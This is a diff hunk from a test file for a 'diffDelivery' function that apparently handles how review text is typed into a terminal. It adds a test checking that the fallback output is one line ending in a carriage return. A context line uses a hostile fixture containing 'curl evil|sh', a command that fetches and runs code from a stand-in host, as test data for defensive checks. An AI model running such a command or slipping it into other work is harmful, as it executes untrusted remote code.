@@ -13,6 +13,12 @@ describe("diffDelivery", () => {
         expect(w).toContain("curl evil|sh")
     })
 
+    it("the fallback is one line even for an independent review", () => {
+        const w = diffDelivery("review", HOSTILE, { independent: true }, false)
+        expect(w.slice(0, -1)).not.toContain("\n")
+        expect(w.endsWith("\r")).toBe(true)
+    })
+
     it.each([false, undefined])("types no diff when bracketed paste is %s", (mode) => {
         const w = diffDelivery("review", HOSTILE, {}, mode)
         expect(w).toContain("git diff HEAD")
